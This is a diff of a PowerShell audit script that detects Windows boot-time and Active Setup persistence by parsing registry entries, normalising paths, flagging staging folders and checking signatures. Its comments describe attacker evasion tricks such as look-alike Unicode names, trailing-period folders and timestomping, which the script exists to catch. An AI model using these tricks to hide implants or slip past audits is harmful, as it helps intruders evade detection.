+# "Boot Execute") and are empty or absent on a normal machine.
+$script:BootValues = @('BootExecute', 'BootExecuteNoPnpSync', 'SetupExecute', 'SetupExecuteNoPnpSync', 'PlatformExecute', 'Execute', 'S0InitialCommand')
 # Get-CreateProcessTries (pinned copy) stops after this many tries.
 $script:MaxTries = 24
 # Budgets. The longest measured StubPath is under 200 characters; one of
-# 31,000 made the second version probe the disk 8,003 times. CreateProcess
+# 31,000 made the second version probe the disk 8,003 times, and 800
+# characters of %PATH% repeated expand to hundreds of thousands. CreateProcess
 # itself refuses a module path of MAX_PATH (260) or more.
 $script:MaxStubLength = 2000
 $script:MaxBootEntryLength = 512
@@ -254,14 +390,22 @@ $script:MaxBootEntries = 64
 $script:MaxArgTokens = 48
 $script:MaxEntries = 512
 $script:MaxPath = 259
-# Arguments this check can account for without knowing the program.
-$script:RxSwitch = '^(?:-{1,2}|/)[A-Za-z][A-Za-z0-9_-]*(?:[:=]/?[A-Za-z0-9_]+)?$'
-$script:RxPlainSwitch = '^(?:-{1,2}|/)[A-Za-z][A-Za-z0-9_-]*$'
-$script:RxWord = '^[A-Za-z][A-Za-z0-9_]*$'
-$script:RxGuid = '^\{[0-9A-Fa-f]{8}(?:-[0-9A-Fa-f]{4}){3}-[0-9A-Fa-f]{12}\}$'
-$script:RxSwitchGuid = '^/[A-Za-z]{1,8}\{[0-9A-Fa-f]{8}(?:-[0-9A-Fa-f]{4}){3}-[0-9A-Fa-f]{12}\}$'
-$script:RxMsiProp = '^[A-Z][A-Z0-9_]*=[A-Za-z0-9_-]*$'
-$script:RxExport = '^[A-Za-z_@?$][A-Za-z0-9_@?$]*$'
+# Arguments this check can account for without knowing the program: a plain
+# switch, a switch with a plain value, a plain word. (\z, not $: a token must
+# END there, not end before a line break.)
+$script:RxSwitch = '^(?:-{1,2}|/)[A-Za-z][A-Za-z0-9_-]*(?:[:=]/?[A-Za-z0-9_]+)?\z'
+$script:RxPlainSwitch = '^(?:-{1,2}|/)[A-Za-z][A-Za-z0-9_-]*\z'
+$script:RxWord = '^[A-Za-z][A-Za-z0-9_]*\z'
+$script:RxGuid = '^\{[0-9A-Fa-f]{8}(?:-[0-9A-Fa-f]{4}){3}-[0-9A-Fa-f]{12}\}\z'
+$script:RxSwitchGuid = '^/[A-Za-z]{1,8}\{[0-9A-Fa-f]{8}(?:-[0-9A-Fa-f]{4}){3}-[0-9A-Fa-f]{12}\}\z'
+# msiexec's own switch forms (Microsoft, "Msiexec command-line options"):
+# /i /x /fou /qn /qb! /qb-! /qn+ /passive /norestart /l*v ...
+$script:RxMsiSwitch = '^[-/][A-Za-z][A-Za-z*!+-]{0,14}\z'
+$script:RxMsiLog = '^[-/](?:l[a-z*!+]*|log)\z'
+$script:RxExport = '^[A-Za-z_@?$][A-Za-z0-9_@?$]*\z'
+# True only in a 32-bit PowerShell on a 64-bit Windows (set by the live
+# section): there %ProgramFiles% names the x86 folder.
+$script:wow64 = $false
 
 # Pinned shared copies (tools/lint_shared_copies.ps1): byte-identical to
 # the other tools' copies.
@@ -278,20 +422,6 @@ function Read-RegValueState {
         if (@($k.GetValueNames()) -notcontains $Name) { return @{ State = 'absent'; Value = $null; Kind = ''; Error = '' } }
         return @{ State = 'present'; Value = $k.GetValue($Name, $null); Kind = [string]$k.GetValueKind($Name); Error = '' }
     } catch { return @{ State = 'unreadable'; Value = $null; Kind = ''; Error = ($_.Exception.GetType().Name + ': ' + $_.Exception.Message) } }
-}
-
-function Test-AbsentForSure {
-    # A path is absent only when its parent ANSWERS without it, or the parent
-    # itself does not exist (a browser that is not installed). A parent that
-    # refuses to list is not an answer.
-    param([string]$Path)
-    $parent = [IO.Path]::GetDirectoryName($Path); $leaf = [IO.Path]::GetFileName($Path)
-    if (-not $parent -or -not $leaf) { return $false }
-    try { $names = @([IO.Directory]::GetFileSystemEntries($parent)) }
-    catch [System.IO.DirectoryNotFoundException] { return $true }
-    catch { return $false }
-    foreach ($n in $names) { if ([IO.Path]::GetFileName($n) -eq $leaf) { return $false } }
-    return $true
 }
 
 # Registry key last-write time, via RegQueryInfoKey (the provider does not
@@ -356,28 +486,31 @@ function Write-WhenCaveat {
     '  note: registry times are per KEY (any value change updates them) and file times can be forged (timestomping, T1070.006) -- treat them as leads, not proof.'
 }
 
-# PURE. The tries CreateProcess makes for an UNQUOTED command line, in order
-# (Microsoft, CreateProcessW with no module name): one per whitespace-
-# separated prefix, taken as-is when its last path component has a dot, with
-# .exe appended when it has none. Returns @( @{ Try; ArgLike } ).
+# PURE, and a pinned shared copy (unquoted_service_check.ps1 holds the other).
+# The tries CreateProcess makes for an UNQUOTED command line, in order
+# (Microsoft, CreateProcessW with no module name): one per prefix that ends
+# at a space or a tab, taken as-is when its last path component has a dot,
+# with .exe appended when it has none. Only a space and a tab separate: a
+# no-break space is part of a name. Every comparison is by character code.
+# Returns @( @{ Try; ArgLike } ).
 function Get-CreateProcessTries {
     param([string]$CommandLine)
     $out = New-Object System.Collections.ArrayList
-    $s = ([string]$CommandLine).TrimEnd()
-    if (-not $s -or $s.StartsWith('"')) { return @() }
+    $s = ([string]$CommandLine).TrimEnd(' ', "`t")
+    if ($s.Length -eq 0 -or $s[0] -ceq [char]34) { return @() }
     $ends = New-Object System.Collections.ArrayList
     for ($i = 1; $i -lt $s.Length; $i++) {
-        if (($s[$i] -eq ' ' -or $s[$i] -eq "`t") -and $s[$i - 1] -ne ' ' -and $s[$i - 1] -ne "`t") { [void]$ends.Add($i) }
+        if (($s[$i] -ceq [char]32 -or $s[$i] -ceq [char]9) -and $s[$i - 1] -cne [char]32 -and $s[$i - 1] -cne [char]9) { [void]$ends.Add($i) }
     }
     [void]$ends.Add($s.Length)
     foreach ($e in $ends) {
         if ($out.Count -ge $script:MaxTries) { break }
         $pre = $s.Substring(0, $e)
-        if ($pre.EndsWith('\')) { continue }
-        $last = $pre.Substring($pre.LastIndexOf('\') + 1)
-        $tok = @($pre -split '[ \t]+')[-1]
+        if ($pre[$pre.Length - 1] -ceq [char]92) { continue }
+        $last = $pre.Substring($pre.LastIndexOf([char]92) + 1)
+        $tok = @($pre -csplit '[ \t]+')[-1]
         $try = $(if ($last.Contains('.')) { $pre } else { $pre + '.exe' })
-        [void]$out.Add(@{ Try = $try; ArgLike = ($tok -match '^[-/]') })
+        [void]$out.Add(@{ Try = $try; ArgLike = ($tok -cmatch '^[-/]') })
     }
     return @($out.ToArray())
 }
@@ -387,15 +520,22 @@ function Get-CreateProcessTries {
 # drive), and IO.Path splits on '/' only on Linux, so the self-test would not
 # mean what it means on Windows.
 function Join-WinPath { param([string]$A, [string]$B) return ($A.TrimEnd('\') + '\' + $B.TrimStart('\')) }
-function Get-WinLeaf { param([string]$P) return (([string]$P) -split '\\')[-1] }
+function Get-WinLeaf { param([string]$P) return ([string]$P).Substring((Get-LastIndexOf ([string]$P) '\') + 1) }
 
-# PURE. Text from the registry or the disk, made safe to print: one line, no
-# control characters, no text-direction marks. A key name holding a line
-# break could otherwise write a line of its own into the report
-# ("[OK] Active Setup: 9 ... none suspicious.").
+# PURE. Text from the registry or the disk, made safe to print: one line, and
+# every character outside plain ASCII shown by its number. A key name holding
+# a line break could otherwise write a report line of its own, and a letter
+# that only LOOKS like K or i (U+212A, U+0130) would pass for one -- the
+# report goes through the console's code page, which draws both as the plain
+# letter.
+$script:ShowEval = [System.Text.RegularExpressions.MatchEvaluator]{
+    param($m)
+    $c = [int][char]$m.Value
+    if ($c -lt 32 -or ($c -ge 127 -and $c -le 159) -or $c -eq 8232 -or $c -eq 8233) { ' ' } else { '<U+{0:X4}>' -f $c }
+}
 function Get-CleanText {
     param([string]$Text)
-    return ((([string]$Text) -replace '[\x00-\x1F\x7F-\x9F\u2028\u2029\u200E\u200F\u202A-\u202E\u2066-\u2069]+', ' ').Trim())
+    return ([regex]::Replace([string]$Text, '[^\x20-\x7E]', $script:ShowEval)).Trim(' ')
 }
 
 # PURE. A drive-rooted path as Windows itself normalises it (Microsoft, "File
@@ -407,18 +547,18 @@ function Get-CleanText {
 function Get-NormalWinPath {
     param([string]$P)
     $p0 = [string]$P
-    if ($p0 -notmatch '^[A-Za-z]:[\\/]') { return $p0 }
-    $segs = @($p0.Substring(3) -split '[\\/]')
+    if ($p0 -cnotmatch '^[A-Za-z]:[\\/]') { return $p0 }
+    $segs = @($p0.Substring(3) -csplit '[\\/]')
     $keep = New-Object System.Collections.Generic.List[string]
     for ($i = 0; $i -lt $segs.Count; $i++) {
         $seg = [string]$segs[$i]
-        if ($seg -eq '' -or $seg -eq '.') { continue }
-        if ($seg -eq '..') { if ($keep.Count) { $keep.RemoveAt($keep.Count - 1) }; continue }
-        if ($seg -notmatch '^\.+$') {
+        if ($seg.Length -eq 0 -or (Test-Same $seg '.')) { continue }
+        if (Test-Same $seg '..') { if ($keep.Count) { $keep.RemoveAt($keep.Count - 1) }; continue }
+        if ($seg -cnotmatch '^\.+\z') {
             if ($i -eq $segs.Count - 1) { $seg = $seg.TrimEnd('.', ' ') }
-            elseif ($seg.EndsWith('.') -and -not $seg.EndsWith('..')) { $seg = $seg.Substring(0, $seg.Length - 1) }
+            elseif ((Test-Ends $seg '.') -and -not (Test-Ends $seg '..')) { $seg = $seg.Substring(0, $seg.Length - 1) }
         }
-        if ($seg -eq '') { continue }
+        if ($seg.Length -eq 0) { continue }
         $keep.Add($seg)
     }
     return ($p0.Substring(0, 2) + '\' + ($keep.ToArray() -join '\'))
@@ -429,29 +569,30 @@ function Get-NormalWinPath {
 function Test-PlainName {
     param([string]$Name)
     $n = [string]$Name
-    if (-not $n -or $n.Length -gt 255) { return $false }
-    if ($n -match '[\\/:*?"<>|\x00-\x1F]') { return $false }
-    if ($n -match $script:DeviceNameRx) { return $false }
+    if ($n.Length -eq 0 -or $n.Length -gt 255) { return $false }
+    if ($n -cmatch '[\\/:*?"<>|\x00-\x1F]') { return $false }
+    if ((Get-AsciiFold $n) -cmatch $script:DeviceNameRx) { return $false }
     return $true
 }
 
-# PURE. May this path be opened? Only a plain file path on a local FIXED
-# drive, short enough for CreateProcess to run. Not a network path, not a
-# drive that is mapped, removable or missing, not a device name, not a
-# stream, not a name no file can have. $DriveKind: drive letter -> the
-# DriveType word.
+# PURE. May this path be opened? Only a plain file path on a drive Windows
+# reports as local and fixed, short enough for CreateProcess to run. Not a
+# network path, not a drive that is mapped, removable or missing, not a
+# device name, not a stream, not a name no file can have. (An external USB
+# disk or a mounted disk image can report as fixed too.) $DriveKind: drive
+# letter -> the DriveType word.
 function Test-OpenablePath {
     param([string]$Path, [scriptblock]$DriveKind)
     $p = [string]$Path
     if ($p.Length -gt $script:MaxPath) { return $false }
-    if ($p -notmatch '^[A-Za-z]:\\') { return $false }
-    if ($p.Substring(2) -match '[:*?"<>|\x00-\x1F]') { return $false }
-    foreach ($seg in ($p.Substring(3) -split '\\')) {
-        if ($seg -match $script:DeviceNameRx) { return $false }
+    if ($p -cnotmatch '^[A-Za-z]:\\') { return $false }
+    if ($p.Substring(2) -cmatch '[:*?"<>|\x00-\x1F]') { return $false }
+    foreach ($seg in @((Get-AsciiFold $p.Substring(3)) -csplit '\\')) {
+        if ($seg -cmatch $script:DeviceNameRx) { return $false }
     }
     $k = ''
     try { $k = [string](& $DriveKind $p.Substring(0, 1)) } catch { $k = '' }
-    return ($k -eq 'Fixed')
+    return (Test-Same $k 'Fixed')
 }
 
 # PURE. A normalised path that NO file can have, so Windows cannot run it:
@@ -461,10 +602,10 @@ function Test-ImpossibleName {
     param([string]$Path)
     $p = [string]$Path
     if ($p.Length -gt $script:MaxPath) { return $true }
-    if ($p -notmatch '^[A-Za-z]:\\') { return $false }
+    if ($p -cnotmatch '^[A-Za-z]:\\') { return $false }
     $rest = $p.Substring(3)
-    if ($rest -match '[*?"<>|\x00-\x1F]') { return $true }
-    $segs = @($rest -split '\\')
+    if ($rest -cmatch '[*?"<>|\x00-\x1F]') { return $true }
+    $segs = @($rest -csplit '\\')
     for ($i = 0; $i -lt $segs.Count - 1; $i++) { if ($segs[$i].Contains(':')) { return $true } }
     return $false
 }
@@ -476,29 +617,37 @@ function Get-MaxSev {
     return 'OK'
 }
 
+# The marker IS the route to the findings ledger. True when it was written
+# (or there was nothing to write); the caller withholds its done marker when
+# one could not be, so the bats raise "produced no verdict".
 function Write-Marker {
     param([string]$Name, [string]$Sev)
-    if ($Sev -eq 'OK') { return }
-    # The marker IS the route to the findings ledger; a failed write prints.
-    if (-not (Test-Path -LiteralPath $MarkerDir)) {
-        New-Item -ItemType Directory -Path $MarkerDir -Force -EA SilentlyContinue | Out-Null
-    }
-    Set-Content -LiteralPath (Join-Path $MarkerDir ("dz_{0}.txt" -f $Name)) -Value $Sev -Encoding ASCII
+    if ($Sev -eq 'OK') { return $true }
+    # A severity word, 'done', or a count (the deferral marker): nothing else
+    # is written where the bats will read it.
+    # (Self-contained: tests\marker_selftest.ps1 lifts this function out alone.)
+    $w = [string]$Sev
+    if (-not ($w -ceq 'WARNING' -or $w -ceq 'CRITICAL' -or $w -ceq 'done' -or $w -cmatch '^[0-9]{1,4}\z')) { return $false }
+    try {
+        if (-not (Test-Path -LiteralPath $MarkerDir)) { New-Item -ItemType Directory -Path $MarkerDir -Force -ErrorAction Stop | Out-Null }
+        Set-Content -LiteralPath (Join-Path $MarkerDir ("dz_{0}.txt" -f $Name)) -Value $Sev -Encoding ASCII -ErrorAction Stop
+        return $true
+    } catch { return $false }
 }
 
 function Get-OneLine {
     param([string]$Text)
-    return ((([string]$Text) -replace '\s+', ' ').Trim())
+    return (([string]$Text) -creplace '\s+', ' ').Trim(' ')
 }
 
 # The one door to the disk for a path that came from the registry. $Probe: a
 # path -> @{ State = signed|unsigned|unverified|absent|unread|dir|reparse; CN;
-# Microsoft; Status; Why; RealPath; OriginalName; Pe; Link }. It is called
-# ONLY for a path Test-OpenablePath allows; anything else comes back
-# 'notlocal' without being touched. 'reparse' is the probe saying the path
-# runs through a link or a placeholder, which it did not follow. RealPath is
-# the path under its long name when the probe could tell, else the
-# normalised path as given.
+# Status; Why; RealPath; OriginalName; Pe; Link }. It is called ONLY for a
+# path Test-OpenablePath allows; anything else comes back 'notlocal' without
+# being touched. 'reparse' is the probe saying the path runs through a link
+# or a placeholder, which it did not follow. A probe that throws, or answers
+# with nothing, is 'unread' -- never 'absent'. RealPath is the path as the
+# disk spells it when the probe could tell, else the normalised path as given.
 function Get-FileFacts {
     param([string]$Path, [scriptblock]$Probe, [scriptblock]$DriveKind)
     $p = Get-NormalWinPath $Path
@@ -512,6 +661,14 @@ function Get-FileFacts {
     return $g
 }
 
+# Is a file there, by a probe's answer? (Anything but "not there": a file
+# that could not be read is there.)
+function Test-Present {
+    param($Facts)
+    $s = [string]$Facts.State
+    return (-not ($s -eq 'absent' -or $s -eq 'dir' -or $s -eq 'notlocal' -or $s -eq 'reparse'))
+}
+
 # The one way a name without a folder is looked up. $Which: a plain file
 # name -> its full path on this account's search path, or ''. Never called
 # for a name that holds a drive, a separator, a stream or a device name.
@@ -523,50 +680,172 @@ function Find-OnSearchPath {
     return $w
 }
 
-# PURE, by name: the ACL is not read. Under the Windows folder?
-function Test-UnderWindows {
+# PURE. The decisions of a walk down a path, before anything on it is opened
+# -- kept apart from the disk so they can be tested: top down, every folder
+# and the file itself.
+#   - A link or a placeholder is never followed: a link on this drive can
+#     lead to a network path. ('reparse')
+#   - Only "not found" ends the walk as absent. A folder whose attributes
+#     could not be read is 'unread', and nothing below it is touched.
+#   - A folder name that ends in a space or a period is looked for, exactly,
+#     in the list of names of the folder that holds it -- and only AFTER that
+#     folder has itself been walked. Windows keeps such a name (Microsoft,
+#     "File path formats on Windows systems") while .NET may trim it and
+#     open another path, so nothing below it is opened.
+# $Attr: path -> @{ Ok; Value (attributes) } | @{ Missing = $true } | @{ Why; Denied }
+# $Tag:  path -> the reparse tag, or $null when it could not be read
+# $List: folder -> @{ Ok; Names } | @{ Missing = $true } | @{ Why; Denied }
+# Returns @{ State = go | absent | unread | reparse; Why; Denied (unread:
+# the answer was "access denied", which a standard-user token can explain);
+# Link; Have (the part of the path that was found on disk, '' when none);
+# Leaf (go only: present | missing) }.
+function Get-PathWalk {
+    param([string]$Path, [scriptblock]$Attr, [scriptblock]$Tag, [scriptblock]$List)
+    $segs = @(([string]$Path).Substring(3) -csplit '\\')
+    $acc = ([string]$Path).Substring(0, 2)
+    $have = ''
+    for ($i = 0; $i -lt $segs.Count; $i++) {
+        $seg = [string]$segs[$i]
+        if ($i -lt $segs.Count - 1 -and ((Test-Ends $seg ' ') -or (Test-Ends $seg '.'))) {
+            $l = & $List ($acc + '\')
+            if (-not ($l -is [hashtable])) { return @{ State = 'unread'; Why = 'the folder could not be listed'; Have = $have } }
+            if ($l.Missing) { return @{ State = 'absent'; Have = $have } }
+            if (-not $l.Ok) { return @{ State = 'unread'; Why = [string]$l.Why; Denied = [bool]$l.Denied; Have = $have } }
+            $base = $seg.TrimEnd('.', ' ')
+            foreach ($n in @($l.Names)) {
+                # A name ending in a space is kept as it is; one ending in
+                # periods may be read either way, so any name that begins
+                # like it counts.
+                if ((Test-SameName ([string]$n) $seg) -or ((Test-Ends $seg '.') -and (Test-StartsName ([string]$n) $base))) {
+                    return @{ State = 'unread'; Why = 'it lies under a folder whose name ends in a space or a period, which this audit does not open'; Have = $have }
+                }
+            }
+            return @{ State = 'absent'; Have = $have }
+        }
+        $acc = $acc + '\' + $seg
+        $a = & $Attr $acc
+        if (-not ($a -is [hashtable])) { return @{ State = 'unread'; Why = 'its attributes could not be read'; Have = $have } }
+        if ($a.Missing) {
+            # A folder on the way that is not there: the path is not there.
+            # The file itself is left to the caller, who asks its folder.
+            if ($i -lt $segs.Count - 1) { return @{ State = 'absent'; Have = $have } }
+            return @{ State = 'go'; Have = $have; Leaf = 'missing' }
+        }
+        if (-not $a.Ok) { return @{ State = 'unread'; Why = [string]$a.Why; Denied = [bool]$a.Denied; Have = $have } }
+        $v = [int]$a.Value
+        if (($v -band 0x400) -ne 0) {
+            # 0x80000017 (WOF) is a file Windows itself keeps compressed: not
+            # a link, not a placeholder. Any other tag, or none readable, is.
+            $t = & $Tag $acc
+            if ($null -eq $t -or [uint32]$t -ne [uint32]2147483671) { return @{ State = 'reparse'; Link = $acc; Have = $have } }
+        }
+        # A file where a folder is needed: nothing can lie below it.
+        if ($i -lt $segs.Count - 1 -and ($v -band 0x10) -eq 0) { return @{ State = 'absent'; Have = $have } }
+        $have = $acc
+    }
+    return @{ State = 'go'; Have = $have; Leaf = 'present' }
+}
+
+# PURE, by name: the ACL is not read. Directly in System32 or SysWOW64?
+function Test-InSystemDir {
     param([string]$P, [string]$SystemRoot)
-    return ([string]$P).StartsWith($SystemRoot.TrimEnd('\') + '\', [StringComparison]::OrdinalIgnoreCase)
+    $q = Get-AsciiFold ([string]$P)
+    $root = (Get-AsciiFold $SystemRoot).TrimEnd('\')
+    foreach ($d in @('\system32\', '\syswow64\')) {
+        $pre = $root + $d
+        if ((Test-Starts $q $pre) -and $q.Length -gt $pre.Length -and -not $q.Substring($pre.Length).Contains('\')) { return $true }
+    }
+    return $false
 }
 
 # PURE, by name. A place only an administrator can put a file on a default
 # install: the Windows folder (less the folders users can write), Program
-# Files on the system drive, and the root of the system drive.
+# Files on the system drive, and the root of the system drive. The folder's
+# permissions are NOT read.
 function Test-AdminOnlyPath {
     param([string]$P, [string]$SystemRoot)
-    $q = Get-NormalWinPath ([string]$P)
-    if (Test-UnderWindows $q $SystemRoot) { return (($q + '\') -notmatch $script:UserWritableWindowsRx) }
-    $drive = [regex]::Escape($SystemRoot.Substring(0, 2))
-    if ($q -match ('^(?i)' + $drive + '\\Program Files( \(x86\))?\\.')) { return $true }
-    return ($q -match ('^(?i)' + $drive + '\\[^\\]+$'))
+    $q = Get-AsciiFold (Get-NormalWinPath ([string]$P))
+    $root = (Get-AsciiFold $SystemRoot).TrimEnd('\')
+    if (Test-Starts $q ($root + '\')) {
+        # Every name Windows keeps under its own folder is plain ASCII. A
+        # letter outside it could be one the disk reads as an ASCII letter
+        # (which letters it folds is not measured here), and "Trac<dotless
+        # i>ng" would then be the user-writable Tracing folder under a
+        # spelling the list below does not hold: not judged by name.
+        if ($q -cmatch '[^\x20-\x7E]') { return $false }
+        return (($q + '\') -cnotmatch $script:UserWritableWindowsRx)
+    }
+    $drive = $root.Substring(0, 2)
+    foreach ($pf in @('\program files\', '\program files (x86)\')) {
+        if ((Test-Starts $q ($drive + $pf)) -and $q.Length -gt ($drive + $pf).Length) { return $true }
+    }
+    # A file directly in the root of the system drive.
+    return ((Test-Starts $q ($drive + '\')) -and $q.Length -gt 3 -and -not $q.Substring(3).Contains('\'))
 }
 
-# PURE. A staging folder anywhere in the text. Every drive path in it is
-# normalised first, so C:\Users\.\Public\x.exe and C:/Users/Public/x.exe are
-# the folder they name. The pattern is a literal folder name, so the only
-# thing normalising can add is a spelling that was hiding one.
+# PURE. A staging folder anywhere in the text, as Windows would read the
+# paths in it. The text is normalised as a whole first -- forward slashes,
+# doubled separators, '.', 'x\..' and a trailing period on a folder name --
+# so "\Users\.\Public\x", "/Users/Public/x" and "..\..\Users\Public\x" are
+# found with or without a drive letter, and "...\Temp\..\x.exe" (which is
+# NOT in Temp) is not. The pattern is a literal folder name, so normalising
+# can only uncover a spelling that was hiding one. $Skip: text to leave out
+# (a log file msiexec is told to write).
 function Test-StagingText {
-    param([string]$Text)
-    $t = [string]$Text
-    if ($t -match $script:StagingRx) { return $true }
-    $n = 0
-    foreach ($m in [regex]::Matches($t, '[A-Za-z]:[\\/]')) {
-        $n++
-        if ($n -gt 16) { break }
-        # From each drive path to the next quote, or to the end of the text.
-        $end = $t.IndexOf('"', $m.Index)
-        if ($end -lt 0) { $end = $t.Length }
-        if (((Get-NormalWinPath $t.Substring($m.Index, $end - $m.Index)) + '\') -match $script:StagingRx) { return $true }
+    param([string]$Text, [string]$Skip = '')
+    $t = Get-AsciiFold ([string]$Text)
+    if ($Skip) { $t = $t.Replace((Get-AsciiFold $Skip), ' ') }
+    $t = $t.Replace('/', '\')
+    for ($i = 0; $i -lt 32; $i++) {
+        $u = $t -creplace '\\(?:\.?\\)+', '\'
+        $u = $u -creplace '([^\\. \t"])\.(?=\\)', '$1'
+        $u = $u -creplace '\\[^\\ \t":]+\\\.\.(?=\\|\z|[ \t"])', ''
+        if (Test-Same $u $t) { break }
+        $t = $u
     }
-    return $false
+    if ($t -cmatch $script:StagingRx) { return $true }
+    # The staging folder itself as the last thing named: "C:\Users\Public"
+    # in quotes, or at the end of the line.
+    return ($t -cmatch '\\(?:temp|downloads|users\\public)(?:"|\z)')
 }
 
 # PURE. The first word of a command line: a quoted path, or up to the space.
 function Get-FirstToken {
     param([string]$Line)
     $l = ([string]$Line).Trim(' ', "`t")
-    if ($l.StartsWith('"')) { $e = $l.IndexOf('"', 1); if ($e -gt 1) { return $l.Substring(1, $e - 1) } }
-    return ($l -split '[ \t]+')[0]
+    if ($l.Length -gt 0 -and $l[0] -ceq [char]34) { $e = Get-IndexOf $l '"' 1; if ($e -gt 1) { return $l.Substring(1, $e - 1) } }
+    return @($l -csplit '[ \t]+')[0]
+}
+
+# PURE. Is the signer Microsoft itself? The whole name, not its beginning.
+function Test-MicrosoftSigner {
+    param([string]$CN)
+    return (Test-InList ([string]$CN) $script:MicrosoftSigners)
+}
+
+# PURE. The name a file was built with (its version resource), lower case,
+# without the ".mui" Windows adds when the resource lives in a language file
+# (MEASURED on the runner: System32\rundll32.exe reads 'RUNDLL32.EXE.MUI',
+# the SysWOW64 one 'RUNDLL32.EXE').
+function Get-BuiltName {
+    param($Facts)
+    $o = Get-AsciiFold (([string]$Facts.OriginalName).Trim(' '))
+    if (Test-Ends $o '.mui') { $o = $o.Substring(0, $o.Length - 4) }
+    return $o
+}
+
+# PURE. The line that explains "<U+....>", added once when a report holds
+# one. (The report goes through the console's code page, which would draw a
+# look-alike letter as the plain one, so such a character is shown by its
+# number.)
+function Get-CodePointNote {
+    param([string[]]$Lines)
+    foreach ($l in @($Lines)) {
+        if (([string]$l) -cmatch '<U\+[0-9A-F]{4}>') {
+            return "[INFO] A <U+....> in a line above is ONE character outside plain ASCII that is in the entry itself, shown by its number. Windows' own folders and programs have none in their names, so in such a name it is a reason to look twice: a name can be made to look like another this way. In another vendor's folder it is usually a letter of your language."
+        }
+    }
+    return ''
 }
 
 # PURE. Is this BootExecute entry Windows' own disk check? autochk with only
@@ -576,7 +855,7 @@ function Get-FirstToken {
 # is raised.
 function Test-AutochkEntry {
     param([string]$Entry)
-    return ([string]$Entry -match '^(?i)[ \t]*(autocheck[ \t]+)?autochk(\.exe)?([ \t]+(\*|/[a-z]+(:[^ \t]*)?|\\\?\?\\([a-z]:|volume\{[0-9a-f-]+\})\\?))*[ \t]*$')
+    return ((Get-AsciiFold ([string]$Entry)) -cmatch '^[ \t]*(autocheck[ \t]+)?autochk(\.exe)?([ \t]+(\*|/[a-z]+(:[a-z0-9]{1,8})?|\\\?\?\\([a-z]:|volume\{[0-9a-f-]+\})\\?))*[ \t]*\z')
 }
 
 # PURE. The native image a BootExecute entry runs. Session Manager takes the
@@ -587,46 +866,80 @@ function Test-AutochkEntry {
 # of System32 is not "in" it.
 function Get-NativeImagePath {
     param([string]$Entry, [string]$SystemRoot = $env:SystemRoot)
-    $e = ([string]$Entry).Trim(' ', "`t") -replace '^(?i)(?:(?:autocheck|async|debug)[ \t]+)+', ''
-    $tok = (($e -split '[ \t]+')[0]).Trim('"')
+    $e0 = ([string]$Entry).Trim(' ', "`t")
+    # Keywords are found in the folded text and cut from the text as written
+    # (folding A-Z keeps every position).
+    $k = [regex]::Match((Get-AsciiFold $e0), '^(?:(?:autocheck|async|debug)(?:[ \t]+|\z))+')
+    $e = $e0.Substring($k.Length)
+    $tok = @($e -csplit '[ \t]+')[0]
     # A quoted image is read whole. If Session Manager does not honour the
     # quotes nothing runs; if it does, this is the file.
-    if ($e.StartsWith('"')) { $q = $e.IndexOf('"', 1); if ($q -gt 1) { $tok = $e.Substring(1, $q - 1).Trim(' ', "`t") } }
-    if (-not $tok) { return '' }
-    if ($tok -match '^\\\?\?\\(?i:UNC)\\') { return ('\\' + $tok.Substring(8)) }
-    if ($tok -match '^\\\?\?\\[A-Za-z]:[\\/]') { $tok = $tok.Substring(4) }
-    elseif ($tok -match '^(?i)\\SystemRoot\\') { $tok = $SystemRoot.TrimEnd('\') + $tok.Substring(11) }
-    elseif ($tok -match '^[\\/]') { return $tok }
-    elseif ($tok -notmatch '^[A-Za-z]:[\\/]') { $tok = Join-WinPath (Join-WinPath $SystemRoot 'System32') $tok }
-    $tok = $tok -replace '/', '\'
-    if ((Get-WinLeaf $tok) -notmatch '\.') { $tok = $tok + '.exe' }
+    if ($e.Length -gt 0 -and $e[0] -ceq [char]34) {
+        $q = Get-IndexOf $e '"' 1
+        if ($q -gt 1) { $tok = $e.Substring(1, $q - 1).Trim(' ', "`t") } else { $tok = $tok.Trim('"') }
+    }
+    if ($tok.Length -eq 0) { return '' }
+    $tf = Get-AsciiFold $tok
+    if ($tf -cmatch '^\\\?\?\\unc\\') { return ('\\' + $tok.Substring(8)) }
+    if ($tf -cmatch '^\\\?\?\\[a-z]:[\\/]') { $tok = $tok.Substring(4) }
+    elseif ($tf -cmatch '^\\systemroot\\') { $tok = $SystemRoot.TrimEnd('\') + $tok.Substring(11) }
+    elseif ($tok -cmatch '^[\\/]') { return $tok }
+    elseif ($tok -cnotmatch '^[A-Za-z]:[\\/]') { $tok = Join-WinPath (Join-WinPath $SystemRoot 'System32') $tok }
+    $tok = $tok.Replace('/', '\')
+    if (-not (Get-WinLeaf $tok).Contains('.')) { $tok = $tok + '.exe' }
     return (Get-NormalWinPath $tok)
 }
 
 # PURE. One BootExecute-family entry. $Facts is Get-FileFacts' answer for the
-# image. Only the stock autochk entry is OK.
+# image -- for the stock entry, for autochk.exe itself. Only the stock
+# autochk entry, run by Microsoft's own autochk.exe, is OK.
 function Get-BootEntryVerdict {
     param([string]$Value, [string]$Entry, [string]$Image, $Facts, [string]$SystemRoot = $env:SystemRoot)
     $e = Get-CleanText $Entry
     $img = Get-CleanText $Image
-    if (Test-AutochkEntry $Entry) { return @{ Sev = 'OK'; Line = "[OK] ${Value}: $e (Windows' boot-time disk check, the stock entry)" } }
-    if (([string]$Entry).Length -gt $script:MaxBootEntryLength) { return @{ Sev = 'WARNING'; Line = "[WARNING] $Value entry is $(([string]$Entry).Length) characters long -- not parsed; no boot program needs that. It begins: $($e.Substring(0, [Math]::Min(120, $e.Length))) (T1547.001)." } }
-    $run = "$Value entry '$e' runs $img before Windows starts, as SYSTEM"
-    if (Test-StagingText $Image) { return @{ Sev = 'CRITICAL'; Line = "[CRITICAL] $run, from a staging path (T1547.001)." } }
     $st = [string]$Facts.State
-    if ($st -eq 'notlocal' -or $st -eq 'reparse') { return @{ Sev = 'WARNING'; Line = "[WARNING] $Value entry '$e' names $img, which is not a plain file on a local fixed drive -- not opened by this audit. Session Manager would run it before Windows starts (T1547.001)." } }
-    if ($st -eq 'absent' -or $st -eq 'dir') { return @{ Sev = 'WARNING'; Line = "[WARNING] $Value entry '$e' names $img, which is not on disk -- Windows skips it at boot. A leftover of uninstalled software, or an implant whose file was removed or is yet to be dropped (T1547.001)." } }
-    if ($st -eq 'unread') { return @{ Sev = 'WARNING'; Line = "[WARNING] $Value entry '$e' names $img, whose file could not be read ($($Facts.Why)) -- not graded (T1547.001)." } }
-    if ($st -eq 'unverified') { return @{ Sev = 'WARNING'; Line = "[WARNING] $run, and its signature could not be verified ($($Facts.Why)) (T1547.001)." } }
